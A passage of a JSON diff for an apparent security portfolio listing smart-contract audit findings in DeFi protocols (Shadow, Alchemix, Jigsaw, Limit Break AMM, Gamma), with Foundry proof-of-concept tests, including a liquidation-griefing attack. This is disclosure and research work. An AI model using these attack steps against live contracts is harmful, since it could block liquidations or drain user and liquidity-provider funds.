+        "summary": "<p>Liquidity positions can be created with zero liquidity, but no mechanism is available to increase liquidity for them post-creation. This results in either a trapped or unusable position.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p><a href=\"https://cantina.xyz/code/616d8bb4-16ce-4ca9-9ce9-5b99d6e146ef/contracts/shadow/ShadowRangeVault.sol?lines=152,240\">ShadowRangeVault::OpenPosition</a></p>\n<p>In the current implementation, a user can open a new liquidity position by using the ShadowRangeVault::openPosition() function. However, this function does not enforce a minimum liquidity amount and allows the creation of a position with zero liquidity. Once created, there is no exposed or accessible function that enables the user to later increase the liquidity of this existing position.. The system uses unique IDs per position, and creating a new position mints a new contract. Therefore, users are permanently locked into a zero-liquidity position without recourse.</p>"
+          },
+          {
+            "label": "proof of concept",
+            "html": "<p>Create a newfolder called test outside contract folder and create new file and paste the below line of code:-</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Add a Function to increase liquidity or don't allow 0 liquidity position.</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "proof of concept",
+            "lang": "solidity",
+            "code": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.13;\n\nimport {Test} from \"lib/forge-std/src/Test.sol\";\nimport {console2} from \"lib/forge-std/src/console2.sol\";\nimport {IPriceOracle} from \"../contracts/interfaces/IPriceOracle.sol\";\nimport {console} from \"../lib/forge-std/src/console.sol\";\nimport \"../contracts/shadow/ShadowRangeVault.sol\";\nimport \"../contracts/shadow/ShadowRangePositionImpl.sol\";\nimport \"@openzeppelin/contracts/token/ERC20/IERC20.sol\";\nimport {AddressRegistry} from \"../contracts/AddressRegistry.sol\";\nimport {VaultRegistry} from \"../contracts/VaultRegistry.sol\";\nimport {IVault} from \"../contracts/interfaces/IVault.sol\";\nimport {LendingPool} from \"../contracts/lendingpool/LendingPool.sol\";\nimport {ShadowPositionValueCalculator} from \"../contracts/shadow/ShadowPositionValueCalculator.sol\";\nimport {IVault} from \"../contracts/interfaces/IVault.sol\";\n\nimport {IShadowNonfungiblePositionManager} from \"../contracts/interfaces/IShadowNonfungiblePositionManager.sol\";\nimport {IShadowV3Pool} from \"../contracts/interfaces/IShadowV3Pool.sol\";\nimport {IShadowSwapRouter} from \"../contracts/interfaces/IShadowSwapRouter.sol\";\n\ncontract MockPriceOracle is IPriceOracle {\n    mapping(address => uint256) public prices;\n\n    function setTokenPrice(address token, uint256 price) external {\n        prices[token] = price;\n    }\n\n    function getTokenPrice(\n        address token\n    ) public view override returns (uint256) {\n        return prices[token];\n    }\n}\n\ncontract ShadowRange is Test {\n    address public constant TREASURY = address(0x1);\n    IERC20 token0;\n    IERC20 token1;\n\n    VaultRegistry vaultRegistry;\n    AddressRegistry registry;\n    ShadowRangeVault vault;\n    ShadowRangePositionImpl positionImpl;\n\n    IShadowNonfungiblePositionManager shadowNonfungiblePositionManager;\n    IShadowV3Pool shadowV3Pool;\n    IShadowSwapRouter shadowSwapRouter;\n\n    LendingPool public lendingPool;\n    MockPriceOracle priceOracle;\n    ShadowPositionValueCalculator valueCalculator;\n\n    address attacker = address(0xdead);\n    address lender1 = address(0x1337);\n    address lender2 = address(0x1338);\n\n    uint256 public token0ReserveId;\n    uint256 public token1ReserveId;\n    address public token0Address;\n    address public token1Address;\n    address public stakingToken0Address;\n    address public stakingToken1Address;\n    uint256 public initialDepositAmount = 1000 ether;\n\n    address constant WETH9 = 0x039e2fB66102314Ce7b64Ce5Ce3E5183bc94aD38;\n    address constant EGGS = 0xf26Ff70573ddc8a90Bd7865AF8d7d70B8Ff019bC;\n    address constant USDC = 0x29219dd400f2Bf60E5a23d13Be72B486D4038894;\n    address constant ShadowNonFungible =\n        0x12E66C8F215DdD5d48d150c8f46aD0c6fB0F4406;\n    address constant ShadowPool = 0x324963c267C354c7660Ce8CA3F5f167E05649970;\n    address constant ShadowRouter = 0x5543c6176FEb9B4b179078205d7C29EEa2e2d695;\n\n    address constant UNI_ROUTER = 0x2626664c2603336E57B271c5C0b26F421741e481;\n\n    string rpcUrl = \"https://rpc.soniclabs.com\";\n    uint24 tickSpacing = 50;\n\n    function setUp() public {\n        vm.createSelectFork(rpcUrl, 21039807);\n        token0 = IERC20(WETH9);\n        token1 = IERC20(USDC);\n\n        shadowNonfungiblePositionManager = IShadowNonfungiblePositionManager(\n            ShadowNonFungible\n        );\n        shadowV3Pool = IShadowV3Pool(ShadowPool);\n        shadowSwapRouter = IShadowSwapRouter(ShadowRouter);\n\n        // mockRouter = new MockShadowSwapRouter();\n        registry = new AddressRegistry(address(EGGS));\n        vaultRegistry = new VaultRegistry(address(registry));\n        positionImpl = new ShadowRangePositionImpl();\n        priceOracle = new MockPriceOracle();\n        valueCalculator = new ShadowPositionValueCalculator();\n\n        registry.setAddress(AddressId.ADDRESS_ID_TREASURY, TREASURY);\n        registry.setAddress(\n            AddressId.ADDRESS_ID_SHADOW_NONFUNGIBLE_POSITION_MANAGER,\n            address(shadowNonfungiblePositionManager)\n        );\n        registry.setAddress(\n            AddressId.ADDRESS_ID_SHADOW_ROUTER,\n            address(shadowSwapRouter)\n        );\n        registry.setAddress(\n            AddressId.ADDRESS_ID_SHADOW_POSITION_VALUE_CALCULATOR,\n            address(valueCalculator)\n        );\n\n        lendingPool = new LendingPool();\n        lendingPool.initialize(address(registry), address(EGGS));\n\n        // Initialize reserves\n        token0ReserveId = 1; // First reserve will have ID 1\n        lendingPool.initReserve(address(token0));\n\n        token1ReserveId = 2; // Second reserve will have ID 2\n        lendingPool.initReserve(address(token1));\n\n        vault = new ShadowRangeVault();\n        vault.initialize(\n            address(registry),\n            address(vaultRegistry),\n            address(shadowV3Pool),\n            address(positionImpl)\n        );\n\n        // Get eToken addresses\n        token0Address = lendingPool.getETokenAddress(token0ReserveId);\n        token1Address = lendingPool.getETokenAddress(token1ReserveId);\n\n        // Get staking addresses\n        stakingToken0Address = lendingPool.getStakingAddress(token0ReserveId);\n        stakingToken1Address = lendingPool.getStakingAddress(token1ReserveId);\n\n        // Set price oracle\n        registry.setAddress(\n            AddressId.ADDRESS_ID_PRICE_ORACLE,\n            address(priceOracle)\n        );\n        registry.setAddress(\n            AddressId.ADDRESS_ID_VAULT_FACTORY,\n            address(vaultRegistry)\n        );\n        registry.setAddress(\n            AddressId.ADDRESS_ID_LENDING_POOL,\n            address(lendingPool)\n        );\n        vaultRegistry.newVault(address(vault));\n\n        vault.setReserveIds(token0ReserveId, token1ReserveId);\n\n        priceOracle.setTokenPrice(address(token0), 0.5 ether);\n        priceOracle.setTokenPrice(address(token1), 1 ether);\n\n        deal(address(token0), attacker, 100 ether);\n        deal(address(token1), attacker, 100 ether);\n\n        vm.label(attacker, \"Attacker\");\n        vm.label(lender1, \"lender1\");\n        vm.label(lender2, \"lender2\");\n\n        deal(address(token0), lender1, 1_000_000 ether);\n        deal(address(token1), lender1, 1_000_000 ether);\n        deal(address(token0), lender2, 1_000_000 ether);\n        deal(address(token1), lender2, 1_000_000 ether);\n    }\n\n    function testReducingPositionTill98Percent() public {\n        //Steps\n        // 1. Open a Position\n        vm.startPrank(attacker);\n\n        //approve\n        token0.approve(address(vault), type(uint256).max);\n        token1.approve(address(vault), type(uint256).max);\n\n        IVault.OpenPositionParams memory param = IVault.OpenPositionParams({\n            amount0Principal: 10 ether,\n            amount1Principal: 0 ether,\n            amount0Borrow: 0,\n            amount1Borrow: 0 ,\n            amount0SwapNeededForPosition: 0,\n            amount1SwapNeededForPosition: 0,\n            amount0Desired: 10 ether,\n            amount1Desired: 0 ether,\n            deadline: block.timestamp + 1000,\n            tickLower: -1000,\n            tickUpper: 1000,\n            ul: 0,\n            ll: 0\n        });\n        vault.openPosition(param);\n        //fetching and logging the position\n        uint256[] memory PositionId = vault.getPositionIds(attacker);\n        console2.log(\"postion ID is: \", PositionId[0]);\n        //Fetching and looging the Position Info\n        IVault.PositionInfo memory position = vault.getPositionInfos(\n            PositionId[0]\n        );\n        console2.log(\"Position Info\");\n        console2.log(\"Position Info : \", position.owner);\n        console2.log(\"Position ID : \", position.positionId);\n        console2.log(\"Vault ID : \", position.vaultId);\n        console2.log(\"Position Address : \", position.positionAddress);\n        console2.log(\"Shadow Position ID : \", position.shadowPositionId);\n        console2.log(\"Token0 Debt ID : \", position.token0DebtId);\n        console2.log(\"Token1 Debt ID : \", position.token1DebtId);\n        console2.log(\"Tick Lower : \", position.tickLower);\n        console2.log(\"Tick Upper : \", position.tickUpper);\n        console2.log(\"UL : \", position.ul);\n        console2.log(\"LL : \", position.ll);\n        console2.log(\"--------------------------------------------------\");\n\n        vm.stopPrank();\n        console.log(\"Position is created Succefully\");\n        uint256 balanceBeforeToken0 = token0.balanceOf(attacker);\n        uint256 balanceBeforeToken1 = token1.balanceOf(attacker);\n        console2.log(\"Balance Before Token0: \", balanceBeforeToken0);\n        console2.log(\"Balance Before Token1: \", balanceBeforeToken1);\n        console2.log(\"--------------------------------------------------\");\n    }\n}"
+          }
+        ]
+      }
+    ],
+    "private": false
+  },
+  {
+    "slug": "alchemix",
+    "platform": "Cantina",
+    "protocol": "Alchemix V3",
+    "pill": "paper",
+    "rank": "86th / 902",
+    "scope": "Future-yield-backed synthetic loans, transmuter vaults, and yield routing accounting.",
+    "writeup_url": "https://github.com/Ritik-Agarwal50/security-portfolio/tree/main/Alchemix",
+    "findings": [
+      {
+        "title": "User Unable to Withdraw Full Collateral After Redemption",
+        "summary": "<p>The issue revolves around incorrect management of collateral within the contract, resulting in tokens being stuck in the contract and not properly freed. This primarily affects the redemption and withdrawal functions, where collateral is not updated as expected after the operations, causing discrepancies in the user's balance and leading to potential token lockup.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>During the redemption and withdrawal processes, collateral is expected to be freed or updated based on certain logic, but it fails to do so properly. As a result, tokens are not released from the contract, and users are unable to withdraw or redeem the full amount of tokens they expect.</p>\n<p>Claim Redemption: While the claimRedemption function is handling transmutation and redemption well, it doesn't properly free the collateral in some cases, leading to a situation where collateral remains locked within the contract.</p>\n<p>Withdraw: Similarly, in the withdrawal logic, collateral is not being reduced or freed as expected after a withdrawal, causing a buildup of unclaimed tokens within the contract.</p>\n<p>The most likely cause is that the contract is not properly accounting for collateral when users perform certain actions (e.g., redemption and withdrawal). This results in the failure to adjust the collateral value, which is causing tokens to be stuck in the contract.</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Ensure free collateral happens correctly after redemption</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "proof of concept",
+            "lang": "solidity",
+            "code": " function testStateOfUserCollateral() public {\n        uint256 amount = 100e18;\n        uint256 protocolFeePercentage = 1000; // 10% fee (1000 BPS)\n\n        //setting Fees baby\n        vm.startPrank(alOwner);\n        alchemist.setProtocolFee(protocolFeePercentage); // Set protocol fee to 10%\n        vm.stopPrank();\n\n        vm.startPrank(address(0xbeef));\n        SafeERC20.safeApprove(address(fakeYieldToken), address(alchemist), amount + 100e18);\n        alchemist.deposit(amount, address(0xbeef), 0);\n\n        uint256 tokenId = AlchemistNFTHelper.getFirstTokenId(address(0xbeef), address(alchemistNFT));\n        alchemist.mint(tokenId, amount / 2, address(0xbeef));\n        vm.stopPrank();\n\n        //Redemption time baby \n        vm.startPrank(address(0xdad));\n        SafeERC20.safeApprove(address(alToken), address(transmuterLogic) , 50e18);\n        transmuterLogic.createRedemption(50e18);\n        vm.stopPrank();\n        \n        \n        vm.roll(block.number + 5_256_000);\n        \n        (uint256 collateral, uint256 userDebt,uint256 earmarked) = alchemist.getCDP(tokenId);\n        uint256 creditToYield = alchemist.convertDebtTokensToYield(userDebt);\n        uint256 expectedFeeAmount = (creditToYield * protocolFeePercentage) / 10000;\n        address feeReceiver = alchemist.protocolFeeReceiver();\n        uint256 protocolFeeBefore = fakeYieldToken.balanceOf(feeReceiver);\n        uint256 DebtToYeild = alchemist.convertYieldTokensToDebt(userDebt);\n        \n        console.log(\"Pre-Redemption Logs:\");\n        console.log(\"Protocol Fee Before: \", protocolFeeBefore);\n        console.log(\"Collateral: \", collateral);\n        console.log(\"User Debt: \", userDebt);\n        console.log(\"Earmarked: \", earmarked);\n        console.log(\"Credit to Yield: \", creditToYield);\n        console.log(\"Expected Fee Amount: \", expectedFeeAmount);\n        console.log(\"Debt to Yield: \", DebtToYeild);\n        console.log(\" \");\n\n        vm.startPrank(address(0xdad));\n        transmuterLogic.claimRedemption(1);\n        vm.stopPrank();\n\n        alchemist.poke(tokenId);\n\n        // Post-balances\n        (uint256 collatAfter, uint256 userDebtAfter,uint256 earmarkedAfter) = alchemist.getCDP(tokenId);\n        uint256 protocolFeeAfter = fakeYieldToken.balanceOf(feeReceiver);\n        uint256 actualFeeTransferred = protocolFeeAfter - protocolFeeBefore;\n\n\n        creditToYield = alchemist.convertDebtTokensToYield(userDebtAfter    );\n        DebtToYeild = alchemist.convertYieldTokensToDebt(userDebtAfter);\n        console.log(\"Post-Redemption Logs:\");\n        console.log(\"Post Credit To Yeild: \", creditToYield); \n        console.log(\"Protocol Fee After: \", protocolFeeAfter);\n        console.log(\"Earmarked After: \", earmarkedAfter);\n        console.log(\"Collateral After: \", collatAfter);\n        console.log(\"User Debt After: \", userDebtAfter);\n        console.log(\"Actual Fee Transferred: \", actualFeeTransferred);\n        console.log(\"Debt to Yield After: \", DebtToYeild);\n\n        vm.startPrank(address(0xbeef));\n        alchemist.withdraw(44e18,address(0xbeef),tokenId);\n        vm.stopPrank();\n\n        alchemist.poke(tokenId);\n\n\n        (collatAfter, userDebtAfter,earmarkedAfter) = alchemist.getCDP(tokenId);\n        console.log(\n            \" \"\n        );\n        console.log(\"Final Logs:\");\n        console.log(\"Final Collateral: \", collatAfter);\n        console.log(\"Final User Debt: \", userDebtAfter);\n        console.log(\"Final Earmarked: \", earmarkedAfter);\n\n        console.log(\"Yield Token Balance: \", fakeYieldToken.balanceOf(address(0xbeef)));\n        console.log(\"Transmuter Logic Balance: \", fakeYieldToken.balanceOf(address(transmuterLogic)));\n\n\n        vm.startPrank(address(0xbeef));\n        alchemist.withdraw(0.4e18,address(0xbeef),tokenId);\n        vm.stopPrank();\n        alchemist.poke(tokenId);\n        (collatAfter, userDebtAfter,earmarkedAfter) = alchemist.getCDP(tokenId);\n        console.log(\n            \" \"\n        );\n        console.log(\"Final Logs After 0.8e18 Withdraw:\");\n        console.log(\"Final Collateral After 0.8e18 Withdraw: \", collatAfter);\n        console.log(\"Final User Debt After 0.8e18 Withdraw: \", userDebtAfter);\n        console.log(\"Final Earmarked After 0.8e18 Withdraw: \", earmarkedAfter);\n\n        alchemist.poke(tokenId);\n        (collatAfter, userDebtAfter,earmarkedAfter) = alchemist.getCDP(tokenId);\n        console.log(\n            \" \"\n        );\n        console.log(\"Final Logs After 0.8e18 Withdraw:\");\n        console.log(\"Final Collateral After 0.8e18 Withdraw: \", collatAfter);\n        console.log(\"Final User Debt After 0.8e18 Withdraw: \", userDebtAfter);\n        console.log(\"Final Earmarked After 0.8e18 Withdraw: \", earmarkedAfter);\n\n    }\n"
+          }
+        ]
+      },
+      {
+        "title": "Early Redemption Vulnerability in Self-Repayment Loan Protocol Leading to Excessive Fee Transfer",
+        "summary": "<p>The repay function miscalculates and incorrectly transfers the protocol fee amount, resulting in the Entire repayment amount being forwarded to the protocol fee receiver instead of only the expected protocol fee. This causes both user balance inconsistencies and overpayments to the fee receiver.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>Impacted Function - https://cantina.xyz/code/e68909e6-3491-4a94-a707-ecf0c89cf72a/src/AlchemistV3.sol?lines=488,527\nThe core issue lies within the internal handling of the repayment logic in the repay function. Specifically, the function improperly transfers the entire amount of credit to Yield to the protocol fee receiver, without subtracting the expected ProtocolFeeAmount. This results in an overpayment of the fee and an underpayment of the actual debt, thus leaving the user’s debt uncleared despite a full repayment attempt.</p>\n<p>For instance, if a user repays 100 tokens and the protocol fee is 10%, the fee receiver should only receive 10 tokens, while the remaining 90 should go towards paying the debt via the transmuter. However, the implementation sends the full 100 tokens to the fee receiver, breaking the assumption that debt is being reduced.</p>\n<p>This issue breaks the core accounting guarantees of the protocol and can be exploited to either bypass proper debt clearing or cause users to overpay during repayment, particularly when high fees are configured.</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "proof of concept",
+            "lang": "solidity",
+            "code": "\nfunction test_repaymentofDebtFeeIssuee() external {\n    uint256 amount = 100e18;\n    uint256 protocolFeePercentage = 1000; // 10% fee (1000 BPS)\n\n    // Set the protocol fee before testing repayment\n    vm.startPrank(alOwner);  // Set protocol fee as alOwner\n    alchemist.setProtocolFee(protocolFeePercentage);  // Set protocol fee to 10%\n    vm.stopPrank();\n\n    // Simulate deposit + mint\n    vm.startPrank(address(0xbeef));\n    SafeERC20.safeApprove(address(fakeYieldToken), address(alchemist), amount + 100e18);\n    alchemist.deposit(amount, address(0xbeef), 0);\n    uint256 tokenIdFor0xBeef = AlchemistNFTHelper.getFirstTokenId(address(0xbeef), address(alchemistNFT));\n    alchemist.mint(tokenIdFor0xBeef, (amount / 2), address(0xbeef));\n    vm.stopPrank();\n\n    // Fetch user debt before repayment\n    (, uint256 userDebtBefore,) = alchemist.getCDP(tokenIdFor0xBeef);\n\n    // Compute expected fee properly\n    uint256 yieldToDebt = alchemist.convertYieldTokensToDebt(amount);\n    uint256 credit = yieldToDebt > userDebtBefore ? userDebtBefore : yieldToDebt;\n    uint256 creditToYield = alchemist.convertDebtTokensToYield(credit);\n    uint256 expectedFeeAmount = (creditToYield * protocolFeePercentage) / 10000;\n\n    // Pre-balances\n    address feeReceiver = alchemist.protocolFeeReceiver();\n    uint256 preRepayBalance = fakeYieldToken.balanceOf(address(0xbeef));\n    uint256 preRepayProtocolFeeReceiverBalance = fakeYieldToken.balanceOf(feeReceiver);\n\n    // Execute repayment\n    vm.startPrank(address(0xbeef));\n    vm.roll(block.number + 1);  // Ensure next block\n    alchemist.repay(amount, tokenIdFor0xBeef);\n    vm.stopPrank();\n\n    // Post-balances\n    uint256 postRepayBalance = fakeYieldToken.balanceOf(address(0xbeef));\n    uint256 postRepayProtocolFeeReceiverBalance = fakeYieldToken.balanceOf(feeReceiver);\n\n    // Final debt\n    (, uint256 userDebtAfter,) = alchemist.getCDP(tokenIdFor0xBeef);\n\n    // Assertions\n    assertEq(userDebtAfter, userDebtBefore - credit, \"User debt should decrease correctly.\");\n    assertEq(postRepayProtocolFeeReceiverBalance, preRepayProtocolFeeReceiverBalance + expectedFeeAmount, \"BUG: Protocol fee receiver received wrong amount.\");\n    assertEq(postRepayBalance, preRepayBalance - creditToYield, \"User token balance did not decrease correctly.\");\n}\n\n"
+          },
+          {
+            "label": "suggested fix",
+            "lang": "solidity",
+            "code": "    function repay(uint256 amount, uint256 recipientTokenId) public returns (uint256) {\n        _checkArgument(amount > 0);\n        _checkForValidAccountId(recipientTokenId);\n        Account storage account = _accounts[recipientTokenId];\n        // Check that the user did not mint in this same block\n        // This is used to prevent flash loan repayments\n        if (block.number == account.lastMintBlock) revert CannotRepayOnMintBlock();\n\n        // Query transmuter and earmark global debt\n        _earmark();\n\n        // Sync current user debt before deciding how much is available to be repaid\n        _sync(recipientTokenId);\n\n        uint256 debt;\n\n        // Burning yieldTokens will pay off all types of debt\n        _checkState((debt = account.debt) > 0);\n\n        uint256 yieldToDebt = convertYieldTokensToDebt(amount);\n        uint256 credit = yieldToDebt > debt ? debt : yieldToDebt;\n        uint256 creditToYield = convertDebtTokensToYield(credit);\n\n        // Repay debt from earmarked amount of debt first\n        uint256 earmarkToRemove = credit > account.earmarked ? account.earmarked : credit;\n        account.earmarked -= earmarkToRemove;\n\n        // Debt is subject to protocol fee similar to redemptions\n        account.collateralBalance -= (creditToYield * protocolFee) / BPS;\n\n        _subDebt(recipientTokenId, credit);\n\n        // Transfer the repaid tokens to the transmuter.\n        \n-        TokenUtils.safeTransferFrom(yieldToken, msg.sender, transmuter, creditToYield);\n-        TokenUtils.safeTransfer(yieldToken, protocolFeeReceiver, creditToYield );\n \n+        uint256 feeAmount = creditToYeild * protocolFee / BPS;\n+       TokenUtils.safeTransfer(yieldToken, protocolFeeReceiver, feeAmount);\n+       TokenUtils.safeTransferFrom(yieldToken, msg.sender, transmuter, creditToYield - feeAmount);\n\n        emit Repay(msg.sender, amount, recipientTokenId, creditToYield);\n\n        return creditToYield;\n    }\n"
+          }
+        ]
+      }
+    ],
+    "private": false
+  },
+  {
+    "slug": "jigsaw",
+    "platform": "Cantina",
+    "protocol": "Jigsaw Protocol",
+    "pill": "paper",
+    "rank": "92nd / 759",
+    "scope": "Lending market with dynamic collateralization ratios and automated liquidation cascades.",
+    "writeup_url": "https://github.com/Ritik-Agarwal50/security-portfolio/tree/main/Jigsaw-contracts",
+    "findings": [
+      {
+        "title": "Repayments and liquidations can be forced to revert by an attacker that repays minuscule amount of shares",
+        "summary": "<p>A front-running griefing attack allows an attacker to prevent or block liquidations by slightly manipulating collateral or debt amounts, causing key protocol checks to fail and revert the liquidation transaction.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The liquidation function verifies that the liquidation amount _jUsdAmount does not exceed the user's borrowed amount and that the user’s position is liquidatable. An attacker with front-running capability can add a minimal amount (e.g., 1 wei or 1 unit of collateral) to the user's balance or repay just enough debt to fail the isLiquidatable check or make _jUsdAmount &gt; borrowed. This causes the liquidation transaction to revert, effectively blocking liquidation.</p>\n<p>This breaks the protocol’s security guarantees around solvency and liquidation finality, as liquidations are critical to maintaining the health of the protocol. By causing legitimate liquidations to fail, the attacker can keep underwater positions active, increasing systemic risk.</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Allow to attempt to repay an unlimited amount of shares. Send back to the user tokens that were not required for the full repayment.</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "proof of concept",
+            "lang": "solidity",
+            "code": "    function testgriefingAttack() public {\n        address collateral = address(usdc);\n        uint256 collateralAmount = 100_000e6;\n        address userHolding = initiateWithUsdc(user, collateralAmount);\n\n        uint256 userJusdBefore = ISharesRegistry(registries[address(usdc)]).borrowed(userHolding);\n        uint256 userCollateralBefore = ISharesRegistry(registries[address(usdc)]).collateral(userHolding);\n\n        deal(address(jUsd), address(this), userJusdBefore);\n        deal(address(usdc), address(this), 0);\n\n        uint256 totalSupplyBefore = jUsd.totalSupply();\n    \n\n        // make investment\n         vm.prank(user, user);\n         strategyManager.invest(address(usdc), address(strategyWithoutRewardsMock), userCollateralBefore, 0, \"\");\n\n         ILiquidationManager.LiquidateCalldata memory liquidateCalldata =\n             ILiquidationManager.LiquidateCalldata({ strategies: new address[](1), strategiesData: new bytes[](1) });\n         liquidateCalldata.strategies[0] = address(strategyWithoutRewardsMock);\n\n        usdcOracle.setPriceForLiquidation();\n        deal(address(usdc), user, 1);\n        vm.startPrank(user, user);\n        usdc.approve(address(holdingManager), 1);\n        vm.stopPrank();\n\n        vm.startPrank(user, user);\n        deal(address(jUsd), user, 1);\n        holdingManager.deposit(address(usdc), 1);\n        holdingManager.repay(address(usdc), 1 , true);\n        vm.stopPrank();\n        //vm.expectRevert(\"2003\");\n        liquidationManager.liquidate(user, address(usdc), userJusdBefore, 0, liquidateCalldata);\n\n        (uint256 investedAmount, uint256 totalShares) = IStrategy(strategyWithoutRewardsMock).recipients(userHolding);\n    }\n"
+          }
+        ]
+      },
+      {
+        "title": "Incorrect Handling of Fee-on-Transfer Tokens During Deposits",
+        "summary": "<p>The protocol does not correctly handle Fee-on-Transfer (FoT) tokens during deposit operations, potentially leading to inaccurate accounting of user balances.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>During deposits, the protocol assumes the full token amount is received by the holding contract without accounting for tokens that deduct a fee on transfer. This leads to discrepancies between the actual token amount held and the recorded amount in the state variables, breaking the accounting integrity and potentially allowing users to manipulate balances or cause unexpected failures in liquidation or repayments.</p>\n<p>The supported tokens are USDC, USDT, USDe, USDs, rUSD, BTC, ETH, wETH, wstETH, rswETH, weETH, and ezETH. All these tokens do not support Fee-on-Transfer except USDT, which historically had FoT but currently has FoT disabled in its main implementations. Thus, the protocol's deposit logic is safe for these tokens under current conditions.</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Ensure the protocol implements proper handling for Fee-on-Transfer tokens during deposit operations to prevent discrepancies between transferred amounts and state accounting.</p>"
+          }
+        ],
+        "codes": []
+      }
+    ],
+    "private": false
+  },
+  {
+    "slug": "limitbreak",
+    "platform": "Guardian",
+    "protocol": "Limit Break AMM",
+    "pill": "book",
+    "rank": "validated",
+    "scope": "Specialized automated market maker pricing curve and dynamic slippage invariant bounds.",
+    "writeup_url": "https://github.com/Ritik-Agarwal50/security-portfolio/tree/main/Limit_Break_AMM",
+    "findings": [
+      {
+        "title": "Output Swap Hook Fee Overcharge on Partial Fill LimitBreakAMM",
+        "summary": "<p>The LimitBreakAMM incorrectly calculates and stores beforeSwap token hook fees during output-specified swaps that result in a partial fill. The hook fee is recorded in tokensOwed before the pool executes, based on the user's requested output amount. When the pool only delivers a fraction of that amount (partial fill), the stored fee is never corrected downward. The hook collects fees on the full requested amount even though the pool only partially filled the order. The difference is silently drained from LP reserves on every such swap.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>An output swap is triggered when amountSpecified &lt; 0. The user declares how many tokens they want to receive and the AMM determines how much input they pay. Pool types are allowed to return actualAmountOut &lt; amountOut this is a partial fill and is accepted by the AMM when minAmountSpecified = 0.</p>\n<p>Token hooks are registered on specific ERC20 tokens via amm.setTokenSettings(token, hook, flags). When TOKEN_SETTINGS_BEFORE_SWAP_HOOK_FLAG is set, the AMM calls hook.beforeSwap() before the pool executes and stores the returned fee in tokensOwed. This fee is later collected by the hook beneficiary.</p>\n<p>Step 1 — Hook fee stored (BEFORE pool runs):\n  _applySwapByOutputOutputFees(swapCache, ...)\n    │\n    ├─ hook.beforeSwap(amount = swapCache.amountOut)\n    │        ↑ this is the REQUESTED output (e.g. 1000)\n    │\n    └─ _storeHookFees() → tokensOwed += fee\n             ↑ fee = 10% × 1000 = 100 — WRITTEN NOW, PERMANENTLY\nStep 2 — Pool executes:\n  poolType.swapByOutput(amountOut = 1000)\n    └─ returns actualAmountOut = 700  ← PARTIAL FILL</p>\n<p>What should happen: fee = 10% × 700 = 70 What actually happens: fee = 10% × 1000 = 100 LP loss per swap: 100 − 70 = 30 tokens</p>\n<p>The 30-token overcharge is paid out of the AMM's token balance (LP reserves) when the hook beneficiary later calls collectHookFeesByToken().</p>"
+          }
+        ],
+        "codes": []
+      },
+      {
+        "title": "Stale hook price after reserve cap allows value extraction from liquidity provider",
+        "summary": "<p>SwapByInput function queries the price hook once using the caller's original amount. If the computed output exceed the reserveOut the code internally switched to the SwapByOutput to compute the reduced input required for the capped output, but the hook never re-queried with the actual trade size (which got change). This allow attacker to inflate amountIn to obtain a favorable larger-trade price, let the reserve cap reduce reduce their actual cost and receive far more output than the hook intended for their real trade size</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>SwapByInput working : When a user calls the amm.singleSwap() for an input-based swap, the AMM delegates to SingleProviderPoolType.swapByInput</p>\n<p>It means hooks are designed to price base on trade size. Hook giving the better price to the larger trade.</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Re-query the hook after the reserve cap with the actual executed trade size before calling the SwapByOutput function</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "code snippet",
+            "lang": "solidity",
+            "code": "  // SingleProviderPoolType.sol L323-327\n  swapCache.sqrtPriceCurrentX96 = ISingleProviderPoolHook(swapCache.poolHook)\n      .getPoolPriceForSwap(\n          context,\n          priceParams,   // priceParams.amount = ORIGINAL amountIn\n          swapExtraData\n      );\n\n  // price is cached here and never updated again\n  pools[poolId].lastSqrtPriceX96 = swapCache.sqrtPriceCurrentX96;\n  SingleProviderHelper.swapByInput(swapCache, uint16(poolFeeBPS));\n\n  Inside SingleProviderHelper.swapByInput\n\n  uint256 amountOut = calculateFixedInput(amountInAfterFees, sqrtPriceX96, zeroForOne);\n\n  if (amountOut > swapCache.reserveOut) {\n      // Reserve cap: output capped, input recomputed via swapByOutput\n      swapCache.amountOut = swapCache.reserveOut;\n      swapByOutput(swapCache, poolFeeBPS);\n      // sqrtPriceX96 = stale price (from large amountIn) still in swapCache\n      //   hook is NOT re-queried for actual smaller trade size\n  }\n\n  This is Problem ->\n  struct HookPoolPriceParams {\n      bool inputSwap;\n      bytes32 poolId;\n      address tokenIn;\n      address tokenOut;\n      uint256 amount;   // \"Amount being swapped\" — hook can and should use this\n  }"
+          }
+        ]
+      }
+    ],
+    "private": false
+  },
+  {
+    "slug": "gamma",
+    "platform": "CodeHawks",
+    "protocol": "Gamma Protocol",
+    "pill": "c-sky",
+    "rank": "64th / 110",
+    "scope": "Automated liquidity management, Uniswap v3 fee compounding, and vault rebalancing algorithms.",
+    "writeup_url": "https://github.com/Ritik-Agarwal50/security-portfolio/tree/main/Gamma_Liquidity_Management",
+    "findings": [
+      {
+        "title": "Execution Fee Loss Due to Premature Data Deletion",
+        "summary": "",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>During the execution of the <code>PerpetualVault::_handleReturn()</code> function, the contract burns the user’s shares and deletes their <code>depositInfo</code> mapping before processing execution fee refunds.</p>\n<p>Specifically, <code>_burn(depositId)</code> deletes the <code>depositInfo[depositId]</code> entry, which contains the user’s <code>executionFee</code> data. Immediately after, the refund logic attempts to compare <code>depositInfo[depositId].executionFee</code> to the used fee (<code>usedFee</code>), but since the mapping entry is already deleted, this check never passes.</p>\n<p>As a result, any excess execution fee that should be refunded to the user remains locked, causing a loss of funds.</p>"
+          },
+          {
+            "label": "impact",
